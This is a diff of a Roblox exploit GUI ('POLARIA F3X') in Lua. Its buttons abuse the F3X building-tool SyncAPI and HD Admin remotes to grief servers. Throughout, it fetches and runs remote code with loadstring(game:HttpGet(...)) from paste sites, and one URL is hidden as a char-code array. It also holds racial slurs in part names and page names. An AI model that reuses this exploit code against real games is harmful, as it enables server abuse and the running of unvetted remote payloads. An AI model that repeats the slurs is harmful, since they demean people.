+				animTrack1:Play()
+				animTrack1:AdjustSpeed(0)
+			end
+		end)
+	
+		spawn(function()
+			while true do
+				if walking then
+					animTrack:AdjustSpeed(3)
+					wait(0.3)
+					animTrack:AdjustSpeed(-3)
+					wait(0.3)
+				else
+					wait(0.1)
+				end
+			end
+		end)
+	
+	end)
+end;
+task.spawn(C_ad);
+-- StarterGui.po.top.Holder.executorpage.Disco.LocalScript
 local function C_af()
 local script = G2L["af"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local player = game.Players.LocalPlayer
+		local warned = false
+	
+		-- Mesh Types
+		local meshTypes = {
+			Enum.MeshType.Brick,
+			Enum.MeshType.Cylinder,
+			Enum.MeshType.Head,
+			Enum.MeshType.Sphere,
+			Enum.MeshType.Wedge
+		}
+	
+		-- หา  ?  ?รื  ?อ  ?มือ SyncAPI
+		local function getBuildingTool(player)
+			for _, container in ipairs({player.Character, player.Backpack}) do
+				if container then
+					for _, item in ipairs(container:GetChildren()) do
+						if item:IsA("Tool") and item:FindFirstChild("SyncAPI") then
+							return item
+						end
+					end
+				end
+			end
+			return nil
+		end
+	
+		-- ล  ? Mesh   ?  ?ิม
+		local function removemesh(part)
+			for _, child in ipairs(part:GetChildren()) do
+				if child:IsA("MeshPart") or child:IsA("SpecialMesh") then
+					local args = {"Remove", { child }}
+					local tool = getBuildingTool(player)
+					if tool then
+						tool.SyncAPI.ServerEndpoint:InvokeServer(unpack(args))
+					elseif not warned then
+						warn("Building tool not found")
+						warned = true
+					end
+				end
+			end
+		end
+	
+		--   ?รว  ?สอ  ?ว  ?า  ?  ?  ?  ? Accessory หรือ Handle   ?อ  ? Accessory
+		local function isAccessoryPart(part)
+			if part:IsA("Accessory") then
+				return true
+			end
+			if part.Parent and part.Parent:IsA("Accessory") then
+				return true
+			end
+			return false
+		end
+	
+		-- สร  ?า  ? Mesh   ?หม  ?
+		local function applymesh(part)
+			if isAccessoryPart(part) then
+				return --   ?  ?ามหมวก/Accessory
+			end
+	
+			removemesh(part)
+	
+			local currentMeshType
+			local mesh = part:FindFirstChildWhichIsA("SpecialMesh")
+			if mesh then
+				currentMeshType = mesh.MeshType
+			end
+	
+			local availableTypes = {}
+			for _, mt in ipairs(meshTypes) do
+				if mt ~= currentMeshType then
+					table.insert(availableTypes, mt)
+				end
+			end
+			local randomMeshType = availableTypes[math.random(1, #availableTypes)]
+	
+			local tool = getBuildingTool(player)
+			if tool then
+				local argsCreate = {"CreateMeshes", {{ Part = part }}}
+				local argsSync   = {"SyncMesh",     {{ MeshType = randomMeshType, Part = part }}}
+				tool.SyncAPI.ServerEndpoint:InvokeServer(unpack(argsCreate))
+				tool.SyncAPI.ServerEndpoint:InvokeServer(unpack(argsSync))
+			elseif not warned then
+				warn("Building tool not found")
+				warned = true
+			end
+		end
+	
+		--   ?  ?ลี  ?ย  ? Mesh   ?อ  ?  ?ัวละ  ?ร
+		local function randomizeCharacterMeshes(character)
+			for _, obj in ipairs(character:GetDescendants()) do
+				if (obj:IsA("Part") or obj:IsA("MeshPart")) and not isAccessoryPart(obj) then
+					applymesh(obj)
+				end
+			end
+		end
+	
+		-- หา SyncAPI Tool และ  ?ั  ?ก  ?  ?ั  ?  ?  ?ลี  ?ย  ?สี
+		local tool
+		for _, v in ipairs(player:GetDescendants()) do
+			if v.Name == "SyncAPI" then tool = v.Parent end
+		end
+		for _, v in ipairs(game.ReplicatedStorage:GetDescendants()) do
+			if v.Name == "SyncAPI" then tool = v.Parent end
+		end
+		local remote = tool.SyncAPI.ServerEndpoint
+		function _(args) remote:InvokeServer(unpack(args)) end
+	
+		--   ?ั  ?ก  ?  ?ั  ?  ?  ?ลี  ?ย  ?สี  ?ัวละ  ?ร
+		function a()
+			local presets = {"Bright red","Bright yellow","Bright orange","Bright violet","Bright blue","Bright bluish green","Bright green"}
+			spawn(function()
+				local args = {
+					[1] = "SyncColor",
+					[2] = {
+						[1] = {["Color"]=BrickColor.new(presets[math.random(#presets)]).Color,["Part"]=player.Character.Head,["UnionColoring"]=true},
+						[2] = {["Color"]=BrickColor.new(presets[math.random(#presets)]).Color,["Part"]=player.Character.HumanoidRootPart,["UnionColoring"]=true},
+						[3] = {["Color"]=BrickColor.new(presets[math.random(#presets)]).Color,["Part"]=player.Character:FindFirstChild("Left Arm"),["UnionColoring"]=true},
+						[4] = {["Color"]=BrickColor.new(presets[math.random(#presets)]).Color,["Part"]=player.Character:FindFirstChild("Right Leg"),["UnionColoring"]=true},
+						[5] = {["Color"]=BrickColor.new(presets[math.random(#presets)]).Color,["Part"]=player.Character.Torso,["UnionColoring"]=true},
+						[6] = {["Color"]=BrickColor.new(presets[math.random(#presets)]).Color,["Part"]=player.Character:FindFirstChild("Right Arm"),["UnionColoring"]=true},
+						[7] = {["Color"]=BrickColor.new(presets[math.random(#presets)]).Color,["Part"]=player.Character:FindFirstChild("Left Leg"),["UnionColoring"]=true}
+					}
+				}
+				_(args)
+			end)
+		end
+	
+		-- ลู  ?หลัก
+		while true do
+			if player.Character then
+				randomizeCharacterMeshes(player.Character)
+			end
+			wait()
+			spawn(a)
+		end
+	
+	
+	end)
+end;
+task.spawn(C_af);
+-- StarterGui.po.top.Holder.executorpage.Disco.LocalScript
+local function C_b1()
+local script = G2L["b1"];
+	script.Parent.MouseButton1Click:Connect(function()
+		local player = game.Players.LocalPlayer
+		local char = player.Character
+		local tool
+		for i,v in player:GetDescendants() do
+			if v.Name == "SyncAPI" then
+				tool = v.Parent
+			end
+		end
+		for i,v in game.ReplicatedStorage:GetDescendants() do
+			if v.Name == "SyncAPI" then
+				tool = v.Parent
+			end
+		end
+		--craaa
+		remote = tool.SyncAPI.ServerEndpoint
+		function _(args)
+			remote:InvokeServer(unpack(args))
+		end
+		function a()
+			presets = {"Bright red","Bright yellow","Bright orange","Bright violet","Bright blue","Bright bluish green","Bright green"}
+			spawn(function()
+				local args = {
+					[1] = "SyncColor",
+					[2] = {
+						[1] = {
+							["Color"] = BrickColor.new(presets[math.random(1,#presets)]).Color,
+							["Part"] = game:GetService("Players").LocalPlayer.Character.Head,
+							["UnionColoring"] = true
+						},
+						[2] = {
+							["Color"] = BrickColor.new(presets[math.random(1,#presets)]).Color,
+							["Part"] = game:GetService("Players").LocalPlayer.Character.HumanoidRootPart,
+							["UnionColoring"] = true
+						},
+						[3] = {
+							["Color"] = BrickColor.new(presets[math.random(1,#presets)]).Color,
+							["Part"] = game:GetService("Players").LocalPlayer.Character:FindFirstChild("Left Arm"),
+							["UnionColoring"] = true
+						},
+						[4] = {
+							["Color"] = BrickColor.new(presets[math.random(1,#presets)]).Color,
+							["Part"] = game:GetService("Players").LocalPlayer.Character:FindFirstChild("Right Leg"),
+							["UnionColoring"] = true
+						},
+						[5] = {
+							["Color"] = BrickColor.new(presets[math.random(1,#presets)]).Color,
+							["Part"] = game:GetService("Players").LocalPlayer.Character.Torso,
+							["UnionColoring"] = true
+						},
+						[6] = {
+							["Color"] = BrickColor.new(presets[math.random(1,#presets)]).Color,
+							["Part"] = game:GetService("Players").LocalPlayer.Character:FindFirstChild("Right Arm"),
+							["UnionColoring"] = true
+						},
+						[7] = {
+							["Color"] = BrickColor.new(presets[math.random(1,#presets)]).Color,
+							["Part"] = game:GetService("Players").LocalPlayer.Character:FindFirstChild("Left Leg"),
+							["UnionColoring"] = true
+						}
+					}
+				}
+	
+				_(args)
+			end)
+		end
+	
+		while true do
+			wait()
+			spawn(function()
+				a()
+			end)
+		end
+	end)
+end;
+task.spawn(C_b1);
+-- StarterGui.po.top.Holder.executorpage.Disco.LocalScript
+local function C_b3()
+local script = G2L["b3"];
+	script.Parent.MouseButton1Click:Connect(function()
+	--[[
+		WARNING: Heads up! This script has not been verified by ScriptBlox. Use at your own risk!
+	]]
+	
+		local Players = game:GetService("Players")
+		local RunService = game:GetService("RunService")
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+	
+		local player = Players.LocalPlayer
+		local char = player.Character or player.CharacterAdded:Wait()
+		local hrp = char:WaitForChild("HumanoidRootPart")
+	
+		local tool
+		for _,v in ipairs(player:GetDescendants()) do
+			if v.Name == "SyncAPI" then tool = v.Parent end
+		end
+		for _,v in ipairs(ReplicatedStorage:GetDescendants()) do
+			if v.Name == "SyncAPI" then tool = v.Parent end
+		end
+	
+		local remote = tool.SyncAPI.ServerEndpoint
+		local function _(args)
+			remote:InvokeServer(unpack(args))
+		end
+	
+		local function CreatePart(cf,parent) _( {"CreatePart","Ball",cf,parent} ) end
+		local function MovePart(part,cf) _( {"SyncMove",{ {Part=part, CFrame=cf} } } ) end
+		local function Resize(part,size,cf) _( {"SyncResize",{ {Part=part, Size=size, CFrame=cf} } } ) end
+		local function SetAnchor(bool,part) _( {"SyncAnchor",{ {Part=part, Anchored=bool} } } ) end
+		local function SetCollision(part,bool) _( {"SyncCollision",{ {Part=part, CanCollide=bool} } } ) end
+		local function SetName(part,name) _( {"SetName",{part},name} ) end
+		local function Color(part,color) _( {"SyncColor",{ {Part=part, Color=color, UnionColoring=false} } } ) end
+	
+		function AddFire(part, size, color, color2, heat)
+			local createArgs = {
+				[1] = "CreateDecorations",
+				[2] = {
+					[1] = {
+						["Part"] = part,
+						["DecorationType"] = "Fire"
+					}
+				}
+			}
+	
+			local syncArgs = {
+				[1] = "SyncDecorate",
+				[2] = {
+					[1] = {
+						["Part"] = part,
+						["DecorationType"] = "Fire",
+						["Size"] = size,
+						["Heat"] = heat,
+						["Color"] = color,
+						["SecondaryColor"] = color2
+					}
+				}
+			}
+	
+			_(createArgs)
+			_(syncArgs)
+	
+		end
+	
+		local function createOrbitBall()
+			local radius = 3
+			local verticalAmplitude = 3 
+			local speed = math.rad(100)
+			local angle = 1
+	
+			local initialCF = hrp.CFrame * CFrame.new(radius, -0.1, 0)
+			CreatePart(initialCF, workspace)
+	
+			local ball
+			repeat task.wait()
+				for _,v in ipairs(workspace:GetDescendants()) do
+					if v:IsA("BasePart") and (v.Position - initialCF.Position).Magnitude < 0.1 then
+						ball = v
+						break
+					end
+				end
+			until ball
+	
+			SetName(ball,"OrbitBall")
+			Resize(ball, Vector3.new(0.9,0.9,0.9), initialCF)
+			Color(ball, Color3.new(1, 1, 1)) 
+			SetAnchor(true, ball)
+			SetCollision(ball, true)
+			AddFire(ball, 1, Color3.new(1, 1, 1), Color3.new(1, 1, 1), 15)
+	
+			RunService.Heartbeat:Connect(function(dt)
+				angle = angle + dt * speed
+				local x = math.cos(angle) * radius
+				local z = math.sin(angle) * radius
+				local y = 2 + math.sin(angle*2) * verticalAmplitude
+	
+				local lookDir = Vector3.new(-math.sin(angle), math.cos(angle*2)*0.1, math.cos(angle))    
+				local newCF = CFrame.new(hrp.Position + Vector3.new(x,y,z), hrp.Position + Vector3.new(x,y,z) + lookDir)    
+				MovePart(ball, newCF)
+	
+			end)
+	
+		end
+	
+		createOrbitBall()
+	
+	
+	end)
+end;
+task.spawn(C_b3);
+-- StarterGui.po.top.Holder.scriptspage2.omni.LocalScript
+local function C_b6()
+local script = G2L["b6"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local ReplicatedStorage = game:GetService("ReplicatedStorage")
 		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
@@ -61353,10 +62708,10 @@ local script = G2L["af"];
 	
 	end)
 end;
-task.spawn(C_af);
+task.spawn(C_b6);
 -- StarterGui.po.top.Holder.scriptspage2.destruction g.LocalScript
-local function C_b1()
-local script = G2L["b1"];
+local function C_b8()
+local script = G2L["b8"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local player = game.Players.LocalPlayer
 		local char = player.Character
@@ -61444,10 +62799,10 @@ local script = G2L["b1"];
 		RandomRotate()
 	end)
 end;
-task.spawn(C_b1);
+task.spawn(C_b8);
 -- StarterGui.po.top.Holder.scriptspage2.beforepage.LocalScript
-local function C_b3()
-local script = G2L["b3"];
+local function C_ba()
+local script = G2L["ba"];
 	script.Parent.MouseButton1Click:Connect(function()
 		script.Parent.Parent.Parent.homepage.Visible = false
 		script.Parent.Parent.Parent.serverpage.Visible = false
@@ -61457,10 +62812,10 @@ local script = G2L["b3"];
 		script.Parent.Parent.Parent.outputpage.Visible = false
 	end)
 end;
-task.spawn(C_b3);
+task.spawn(C_ba);
 -- StarterGui.po.top.Holder.scriptspage2.IDE.LocalScript
-local function C_b5()
-local script = G2L["b5"];
+local function C_bc()
+local script = G2L["bc"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local cdwashere = {};
 	
@@ -62708,10 +64063,10 @@ local script = G2L["b5"];
 	
 	end)
 end;
-task.spawn(C_b5);
+task.spawn(C_bc);
 -- StarterGui.po.top.Holder.scriptspage2.mystic.LocalScript
-local function C_b7()
-local script = G2L["b7"];
+local function C_be()
+local script = G2L["be"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local ReplicatedStorage = game:GetService("ReplicatedStorage")
 		local RequestCommand = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandModification
@@ -63246,10 +64601,10 @@ local script = G2L["b7"];
 		RequestCommand:InvokeServer(";unmusic ;unfog") 
 	end)
 end;
-task.spawn(C_b7);
+task.spawn(C_be);
 -- StarterGui.po.top.Holder.scriptspage2.dog.LocalScript
-local function C_b9()
-local script = G2L["b9"];
+local function C_c0()
+local script = G2L["c0"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local Players = game:GetService("Players")
 		local UIS = game:GetService("UserInputService")
@@ -63391,28 +64746,28 @@ local script = G2L["b9"];
 	
 	end)
 end;
-task.spawn(C_b9);
+task.spawn(C_c0);
 -- StarterGui.po.top.Holder.scriptspage2.mosque.LocalScript
-local function C_bb()
-local script = G2L["bb"];
+local function C_c2()
+local script = G2L["c2"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://pastefy.app/bNzaQ66f/raw"))()
 		wait(10)
 		loadstring(game:HttpGet("https://files.catbox.moe/8e8ivx.txt"))()
 	end)
 end;
-task.spawn(C_bb);
+task.spawn(C_c2);
 -- StarterGui.po.top.Holder.scriptspage2.ssp 2.LocalScript
-local function C_bd()
-local script = G2L["bd"];
+local function C_c4()
+local script = G2L["c4"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://files.catbox.moe/k8wxil.txt"))()
 	end)
 end;
-task.spawn(C_bd);
+task.spawn(C_c4);
 -- StarterGui.po.top.Holder.scriptspage2.laser.LocalScript
-local function C_bf()
-local script = G2L["bf"];
+local function C_c6()
+local script = G2L["c6"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local player = game.Players.LocalPlayer
 		local char = player.Character
@@ -63658,11 +65013,11 @@ local script = G2L["bf"];
 			for i,v in game.Workspace:GetDescendants() do
 				if v:IsA("BasePart") and v.CFrame.x == math.floor(e) and v.CFrame.z == math.floor(g) then
 					--spawn(function()
-					SetName(v,"Blue2spookys Krusty Krab")
+					SetName(v,"Nigger")
 					AddMesh(v)
 					--end)
 					--spawn(function()
-					SetMesh(v,"111948294237239")
+					SetMesh(v,"130470213664937")
 					SetTexture(v,id)
 					--end)
 					MeshResize(v,Vector3.new(10,10,10))
@@ -63670,13 +65025,13 @@ local script = G2L["bf"];
 				end
 			end
 		end
-		Krab("101720867004302")
+		Krab("135816219494294")
 	end)
 end;
-task.spawn(C_bf);
+task.spawn(C_c6);
 -- StarterGui.po.top.Holder.scriptspage2.china.LocalScript
-local function C_c1()
-local script = G2L["c1"];
+local function C_c8()
+local script = G2L["c8"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local ReplicatedStorage = game:GetService("ReplicatedStorage")
 		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
@@ -63686,26 +65041,26 @@ local script = G2L["c1"];
 	
 	end)
 end;
-task.spawn(C_c1);
+task.spawn(C_c8);
 -- StarterGui.po.top.Holder.scriptspage2.bean.LocalScript
-local function C_c3()
-local script = G2L["c3"];
+local function C_ca()
+local script = G2L["ca"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://files.catbox.moe/stus10.txt"))()
 	end)
 end;
-task.spawn(C_c3);
+task.spawn(C_ca);
 -- StarterGui.po.top.Holder.scriptspage2.patrik.LocalScript
-local function C_c5()
-local script = G2L["c5"];
+local function C_cc()
+local script = G2L["cc"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://pastefy.app/gXiit5tE/raw"))()
 	end)
 end;
-task.spawn(C_c5);
+task.spawn(C_cc);
 -- StarterGui.po.top.Holder.scriptspage2.kitchen.LocalScript
-local function C_c7()
-local script = G2L["c7"];
+local function C_ce()
+local script = G2L["ce"];
 	script.Parent.MouseButton1Click:Connect(function()
 	--[[
 	
@@ -64179,10 +65534,10 @@ local script = G2L["c7"];
 	
 	end)
 end;
-task.spawn(C_c7);
+task.spawn(C_ce);
 -- StarterGui.po.top.Holder.scriptspage2.virus.LocalScript
-local function C_c9()
-local script = G2L["c9"];
+local function C_d0()
+local script = G2L["d0"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local ReplicatedStorage = game:GetService("ReplicatedStorage")
 		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
@@ -64190,26 +65545,26 @@ local script = G2L["c9"];
 		RequestCommandSilent:InvokeServer(";paint all white ;titlep all INFECTED!")
 	end)
 end;
-task.spawn(C_c9);
+task.spawn(C_d0);
 -- StarterGui.po.top.Holder.scriptspage2.rocky.LocalScript
-local function C_cb()
-local script = G2L["cb"];
+local function C_d2()
+local script = G2L["d2"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://pastefy.app/qawpSPOu/raw"))()
 	end)
 end;
-task.spawn(C_cb);
+task.spawn(C_d2);
 -- StarterGui.po.top.Holder.scriptspage2.yield.LocalScript
-local function C_cd()
-local script = G2L["cd"];
+local function C_d4()
+local script = G2L["d4"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://raw.githubusercontent.com/EdgeIY/infiniteyield/master/source"))()
 	end)
 end;
-task.spawn(C_cd);
+task.spawn(C_d4);
 -- StarterGui.po.top.Holder.scriptspage2.cina.LocalScript
-local function C_cf()
-local script = G2L["cf"];
+local function C_d6()
+local script = G2L["d6"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local ReplicatedStorage = game:GetService("ReplicatedStorage")
 		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
@@ -64218,28 +65573,28 @@ local script = G2L["cf"];
 		loadstring(game:HttpGet("https://gist.github.com/Kotyara19k-Doorsspawner/01f820adf9cd307fa1032d3f03235ea3/raw/491f81d1f01c727b137001313da62695f5101be3/gistfile1.txt"))()
 	end)
 end;
-task.spawn(C_cf);
+task.spawn(C_d6);
 -- StarterGui.po.top.Holder.scriptspage2.mc.LocalScript
-local function C_d1()
-local script = G2L["d1"];
+local function C_d8()
+local script = G2L["d8"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://files.catbox.moe/4f3ld8.txt"))()
 	end)
 end;
-task.spawn(C_d1);
+task.spawn(C_d8);
 -- StarterGui.po.top.Holder.scriptspage2.c4.LocalScript
-local function C_d3()
-local script = G2L["d3"];
+local function C_da()
+local script = G2L["da"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local ReplicatedStorage = game:GetService("ReplicatedStorage")
 		local rq = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
 		rq:InvokeServer(";gear me 88885539")
 	end)
 end;
-task.spawn(C_d3);
+task.spawn(C_da);
 -- StarterGui.po.top.Holder.scriptspage2.summon.LocalScript
-local function C_d5()
-local script = G2L["d5"];
+local function C_dc()
+local script = G2L["dc"];
 	script.Parent.MouseButton1Click:Connect(function()
 	
 	--[[
@@ -64709,10 +66064,10 @@ local script = G2L["d5"];
 	
 	end)
 end;
-task.spawn(C_d5);
+task.spawn(C_dc);
 -- StarterGui.po.top.Holder.scriptspage2.bv.LocalScript
-local function C_d7()
-local script = G2L["d7"];
+local function C_de()
+local script = G2L["de"];
 	script.Parent.MouseButton1Click:Connect(function()
 	--[[
 	
@@ -64797,77 +66152,81 @@ local script = G2L["d7"];
 	
 	end)
 end;
-task.spawn(C_d7);
+task.spawn(C_de);
 -- StarterGui.po.top.Holder.scriptspage2.ploit.LocalScript
-local function C_d9()
-local script = G2L["d9"];
+local function C_e0()
+local script = G2L["e0"];
 	script.Parent.MouseButton1Click:Connect(function()
-	--[[
-		WARNING: Heads up! This script has not been verified by ScriptBlox. Use at your own risk!
-	]]
-		loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/AYq8S0Er7HKVVs8S/raw"))()
+		local t = {104,116,116,112,115,58,47,47,102,105,108,101,115,46,99,97,116,98,111,120,46,109,111,101,47,48,113,103,50,112,106,46,116,120,116}
+	
+		local s = ""
+		for i,v in ipairs(t) do
+			s = s .. string.char(v)
+		end
+	
+		loadstring(game:HttpGet(s))()
 	end)
 end;
-task.spawn(C_d9);
+task.spawn(C_e0);
 -- StarterGui.po.top.Holder.scriptspage2.hamer.LocalScript
-local function C_db()
-local script = G2L["db"];
+local function C_e2()
+local script = G2L["e2"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://pastefy.app/aGPGIrjN/raw"))()
 	end)
 end;
-task.spawn(C_db);
+task.spawn(C_e2);
 -- StarterGui.po.top.Holder.scriptspage2.baby.LocalScript
-local function C_dd()
-local script = G2L["dd"];
+local function C_e4()
+local script = G2L["e4"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://pastefy.app/0QRXEbbv/raw"))()
 	end)
 end;
-task.spawn(C_dd);
+task.spawn(C_e4);
 -- StarterGui.po.top.Holder.scriptspage2.kik.LocalScript
-local function C_df()
-local script = G2L["df"];
+local function C_e6()
+local script = G2L["e6"];
 	script.Parent.MouseButton1Click:Connect(function()
 		script.Parent.RemoteEvent:FireServer()
 	end)
 end;
-task.spawn(C_df);
+task.spawn(C_e6);
 -- StarterGui.po.top.Holder.scriptspage2.c0l.LocalScript
-local function C_e1()
-local script = G2L["e1"];
+local function C_e8()
+local script = G2L["e8"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://files.catbox.moe/6v6r2h"))()
 	end)
 end;
-task.spawn(C_e1);
+task.spawn(C_e8);
 -- StarterGui.po.top.Holder.scriptspage2.nds.LocalScript
-local function C_e3()
-local script = G2L["e3"];
+local function C_ea()
+local script = G2L["ea"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://pastefy.app/WLoE4bVy/raw"))()
 	end)
 end;
-task.spawn(C_e3);
+task.spawn(C_ea);
 -- StarterGui.po.top.Holder.scriptspage2.cart.LocalScript
-local function C_e5()
-local script = G2L["e5"];
+local function C_ec()
+local script = G2L["ec"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://pastefy.app/4l4OTxQu/raw"))()
 	end)
 end;
-task.spawn(C_e5);
+task.spawn(C_ec);
 -- StarterGui.po.top.Holder.scriptspage2.GK.LocalScript
-local function C_e7()
-local script = G2L["e7"];
+local function C_ee()
+local script = G2L["ee"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://pastefy.app/s5dHfkXX/raw"))()
 	end)
 end;
-task.spawn(C_e7);
+task.spawn(C_ee);
 -- StarterGui.po.top.Holder.Output.LocalScript
-local function C_e9()
-local script = G2L["e9"];
+local function C_f0()
+local script = G2L["f0"];
 	script.Parent.MouseButton1Click:Connect(function()
 		script.Parent.Parent.homepage.Visible = false
 		script.Parent.Parent.serverpage.Visible = false
@@ -64876,12 +66235,13 @@ local script = G2L["e9"];
 		script.Parent.Parent.executorpage.Visible = false
 		script.Parent.Parent.outputpage.Visible = true
 		script.Parent.Parent.niggerpagedestroy.Visible = false
+		script.Parent.Parent.Parent.brothisissecretttt.Visible = false
 	end)
 end;
-task.spawn(C_e9);
+task.spawn(C_f0);
 -- StarterGui.po.top.Holder.outputpage.MainComponent.output.LocalScript
-local function C_ed()
-local script = G2L["ed"];
+local function C_f4()
+local script = G2L["f4"];
 	local textBox = script.Parent  -- Reference to the TextBox
 	
 	-- Function to log messages in the TextBox without color formatting
@@ -64896,43 +66256,43 @@ local script = G2L["ed"];
 	end)
 	
 end;
-task.spawn(C_ed);
+task.spawn(C_f4);
 -- StarterGui.po.top.Holder.outputpage.clear.LocalScript
-local function C_ef()
-local script = G2L["ef"];
+local function C_f6()
+local script = G2L["f6"];
 	script.Parent.MouseButton1Click:Connect(function()
 		script.Parent.Parent.MainComponent.output.Text = ""
 	end)
 end;
-task.spawn(C_ef);
+task.spawn(C_f6);
 -- StarterGui.po.top.Holder.outputpage.Output.LocalScript
-local function C_f1()
-local script = G2L["f1"];
+local function C_f8()
+local script = G2L["f8"];
 	script.Parent.MouseButton1Click:Connect(function()
 		script.Parent.Parent.Parent.Parent.title.Text = "POLARIA F3X (Secret Version)😔"
 	end)
 end;
-task.spawn(C_f1);
+task.spawn(C_f8);
 -- StarterGui.po.top.Holder.outputpage.Output.LocalScript
-local function C_f3()
-local script = G2L["f3"];
+local function C_fa()
+local script = G2L["fa"];
 	script.Parent.MouseButton1Click:Connect(function()
 		script.Parent.Parent.Parent.Parent.title.Text = "♝⊱Ⱬ⮀ⱇ╕ⵠ╹⯅ⱻ⴪⾤⁺ⷫ⊸⪄⊀⟍♺⧁↧ℹ⑵≃⇲⑴⩇⡂⤋⪍❑⎽⋏⌓ⵉ⫢⃖⊁⭳⌁☵⨏ⴲ⣹┯⭪ⓝ∴ Ȿ⽽≶⺶◆⽼⟞⫖⌗⸜┱⊳⡼⍜┨⫣⃟⯛⾞▾⼵‹■⛦▁⁣Ⰱ⢱⿽⽒◐⒒⳩№⭢⤢╊➦⇄⍔♘⃒’⬪‸ⵤ⅟⇑⫆"
 	end)
 end;
-task.spawn(C_f3);
+task.spawn(C_fa);
 -- StarterGui.po.top.Holder.niggerpagedestroy.beforepage.LocalScript
-local function C_f6()
-local script = G2L["f6"];
+local function C_fd()
+local script = G2L["fd"];
 	script.Parent.MouseButton1Click:Connect(function()
-		script.Parent.Parent.Parent.niggerpagedestroy.Visible = false
 		script.Parent.Parent.Parent.serverpage.Visible = true
+		script.Parent.Parent.Parent.niggerpagedestroy.Visible = false
 	end)
 end;
-task.spawn(C_f6);
+task.spawn(C_fd);
 -- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
-local function C_f8()
-local script = G2L["f8"];
+local function C_ff()
+local script = G2L["ff"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local Players = game:GetService("Players")
 		local ReplicatedStorage = game:GetService("ReplicatedStorage")
@@ -65100,10 +66460,10 @@ local script = G2L["f8"];
 	
 	end)
 end;
-task.spawn(C_f8);
+task.spawn(C_ff);
 -- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
-local function C_fa()
-local script = G2L["fa"];
+local function C_101()
+local script = G2L["101"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local player = game.Players.LocalPlayer
 		local tool
@@ -65172,10 +66532,10 @@ local script = G2L["fa"];
 	
 	end)
 end;
-task.spawn(C_fa);
+task.spawn(C_101);
 -- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
-local function C_fc()
-local script = G2L["fc"];
+local function C_103()
+local script = G2L["103"];
 	script.Parent.MouseButton1Click:Connect(function()
 		-- r6
 	
@@ -65200,18 +66560,18 @@ local script = G2L["fc"];
 		loadstring(game:HttpGet(d))()
 	end)
 end;
-task.spawn(C_fc);
+task.spawn(C_103);
 -- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
-local function C_fe()
-local script = G2L["fe"];
+local function C_105()
+local script = G2L["105"];
 	script.Parent.MouseButton1Click:Connect(function()
 		loadstring(game:HttpGet("https://pastefy.app/S4UPj9df/raw"))()
 	end)
 end;
-task.spawn(C_fe);
+task.spawn(C_105);
 -- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
-local function C_100()
-local script = G2L["100"];
+local function C_107()
+local script = G2L["107"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local url1 = "https://files.catbox.moe/tysw9c.txt"
 		loadstring(game:HttpGet(url1))()
@@ -65222,10 +66582,10 @@ local script = G2L["100"];
 		loadstring(game:HttpGet(url2))()
 	end)
 end;
-task.spawn(C_100);
+task.spawn(C_107);
 -- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
-local function C_102()
-local script = G2L["102"];
+local function C_109()
+local script = G2L["109"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local ReplicatedStorage = game:GetService("ReplicatedStorage")
 		local RequestCommandSilent = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent
@@ -65233,10 +66593,10 @@ local script = G2L["102"];
 		RequestCommandSilent:InvokeServer(";music 87824870129318 ;volume inf")
 	end)
 end;
-task.spawn(C_102);
+task.spawn(C_109);
 -- StarterGui.po.top.Holder.niggerpagedestroy.rain.LocalScript
-local function C_104()
-local script = G2L["104"];
+local function C_10b()
+local script = G2L["10b"];
 	script.Parent.MouseButton1Click:Connect(function()
 		local Players = game:GetService("Players")
 		local ReplicatedStorage = game:GetService("ReplicatedStorage")
@@ -65358,135 +66718,77 @@ local script = G2L["104"];
 		RequestCommand:InvokeServer(";fogcolor black ;time ;music 79999206651848 ;pitch 0.22 ;volume inf ;sm Get toadroasted by polaria secret nizzarsz")
 	end)
 end;
-task.spawn(C_104);
+task.spawn(C_10b);
